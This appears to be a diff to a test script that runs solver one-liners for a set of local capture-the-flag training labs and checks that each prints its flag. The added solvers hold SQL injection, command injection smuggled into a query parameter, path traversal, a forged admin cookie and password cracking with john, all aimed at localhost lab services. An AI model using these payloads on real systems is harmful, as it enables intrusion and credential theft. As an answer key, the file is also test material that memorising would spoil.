@@ -20,7 +20,7 @@ CAT = json.load(open(os.path.join(HERE, "..", "app", "assets", "mobsec", "labs.j
 
 # Each solver runs in the lab's files/ folder and prints something containing the flag.
 SOLVE = {
-    "linux-01": "find . -name '.*' -type f -exec cat {} \;",
+    "linux-01": "find . -name '.*' -type f -exec cat {} +",
     "linux-02": "chmod 000 flag.txt && (cat flag.txt 2>/dev/null || true) && chmod u+r flag.txt && cat flag.txt",
     "linux-03": "grep -rh MOBSEC notes/ | grep -o 'MOBSEC{[^}]*}'",
     "linux-04": "echo \"MOBSEC{$(grep ERROR app.log | wc -l)}\"",
@@ -41,6 +41,35 @@ SOLVE = {
     "net-02": "tcpdump -r capture.pcap -A 2>/dev/null | grep -o 'password=MOBSEC{[^}]*}' | cut -d= -f2",
     "forensics-01": "strings holiday.png | grep -o 'MOBSEC{[^}]*}'",
     "forensics-02": "file report.pdf; unzip -o -q report.pdf && cat notes.txt",
+    "linux-07": "awk -F: '$3 == 0 && $1 != \"root\" {print $5}' passwd",
+    "linux-08": "MODE=debug ./run.sh",
+    "linux-09": "cat $(find data -size 1337c)",
+    "net-03": "sleep 1; nc -w 2 127.0.0.1 9002 </dev/null",
+    "net-04": "sleep 1; p=$(nmap -sT -p 9100-9200 127.0.0.1 | grep open | cut -d/ -f1); nc -w 2 127.0.0.1 $p </dev/null",
+    "crypto-03": "python3 -c \"s=open('message.txt').read()\nfor k in range(1,26): print(''.join(chr((ord(c)-b-k)%26+b) if c.isalpha() else c for c in s for b in [65 if c.isupper() else 97]))\" | grep '^MOBSEC'",
+    "crypto-04": "python3 -c \"d=open('secret.bin','rb').read();k=d[0]^ord('M');print(bytes(b^k for b in d).decode())\"",
+    "crypto-05": "python3 -c \"\nimport hashlib,re\nt=open('leak.txt').read();s=re.search('salt: (.*)',t)[1];h=re.search('password\\): (.*)',t)[1]\nfor w in open('words.txt').read().split():\n  if hashlib.sha256((s+w).encode()).hexdigest()==h: print('MOBSEC{'+w+'}')\"",
+    "prog-01": "sleep 1; python3 -c \"\nimport socket\nf=socket.create_connection(('127.0.0.1',9003)).makefile('rw')\nwhile True:\n  l=f.readline(); print(l,end='')\n  if '?' not in l: break\n  a,b=l.split(' = ')[0].split(' + '); f.write(str(int(a)+int(b))+'\\n'); f.flush()\"",
+    "pass-04": "cp shadow /tmp/sh.txt; john --format=sha512crypt --wordlist=words.txt /tmp/sh.txt >/dev/null 2>&1; echo \"MOBSEC{$(john --show --format=sha512crypt /tmp/sh.txt | grep brahim | cut -d: -f2)}\"",
+    "web-05": "sleep 1; curl -s http://127.0.0.1:8085/",
+    "web-06": "sleep 1; curl -s 'http://127.0.0.1:8086/profile?id=0'",
+    "web-07": "sleep 1; curl -s -d \"user=admin' --&password=x\" http://127.0.0.1:8087/login",
+    "web-08": "sleep 1; curl -s 'http://127.0.0.1:8088/check?host=x;cat%20flag.txt'",
+    "web-09": "sleep 1; curl -s -b \"token=$(printf '{\"user\": \"admin\"}' | base64)\" http://127.0.0.1:8089/",
+    "web-10": "sleep 1; curl -s 'http://127.0.0.1:8090/download?file=../secret/flag.txt'",
+    "net-05": "tcpdump -r traffic.pcap -n 2>/dev/null | awk '{print $3}' | cut -d. -f1-4 | sort | uniq -c | sort -rn | head -1 | awk '{print \"MOBSEC{\" $2 \"}\"}'",
+    "net-06": "tcpdump -r ftp.pcap -A 2>/dev/null | tr -d '\\n\\r' | grep -o 'PASS MOBSEC{[^}]*}' | sed 's/.*\\.\\.\\.//' ; strings ftp.pcap | tr -d '\\n' | grep -o 'MOBSEC{[^}]*}'",
+    "sys-01": "cat $(find opt -perm -o+w -type f)",
+    "sys-02": "grep -o 'MOBSEC{[^}]*}' home/samir/.bash_history",
+    "sys-03": "grep -ri password srv/",
+    "sys-04": "grep karim sudoers | awk -F/ '{print \"MOBSEC{\" $NF \"}\"}'",
+    "logs-03": "grep Accepted auth.log | awk '{print \"MOBSEC{\" $11 \"_\" $9 \"}\"}'",
+    "forensics-03": "unzip -o -q notes.docx && cat word/media/comment_backup.txt",
+    "forensics-04": "unzip -o -q cat.png 2>/dev/null; cat plans.txt",
+    "soc-01": "grep 'cmd=' access.log | head -1 | cut -d: -f2-4 | cut -d' ' -f1 | awk '{print \"MOBSEC{\" $1 \"}\"}'",
+    "adv-01": "python3 -c \"\nimport re\nK=eval(re.search('K = (.*)',open('checker.py').read())[1])\nprint(''.join(chr((k-i)^0x21) for i,k in enumerate(K))[::-1])\"",
+    "adv-02": "python3 -c \"\nd=open('image.ppm','rb').read().split(b'\\n',3)[3]\nbs=[int(''.join(str(b&1) for b in d[i:i+8]),2) for i in range(0,len(d),8)]\nprint(bytes(bs[:bs.index(0)]).decode())\"",
+    "adv-03": "sleep 1; c=$(curl -s http://127.0.0.1:8091/old/creds.bak); curl -s -H \"Authorization: Basic $c\" -b level=admin http://127.0.0.1:8091/admin",
 }
 
 ok = 0
@@ -49,6 +78,8 @@ for lab in CAT:
     with tarfile.open(os.path.join(HERE, "..", "app", "assets", "mobsec", lab["archive"])) as t:
         t.extractall(d, filter="tar")
     root = os.path.join(d, lab["id"])
+    for rel, mode in lab.get("perms", []):  # as the app does at install
+        os.chmod(os.path.join(root, "files", rel), int(mode, 8))
     pid = None
     if os.path.exists(os.path.join(root, "start.sh")):
         subprocess.run(["sh", os.path.join(root, "start.sh")], check=True)
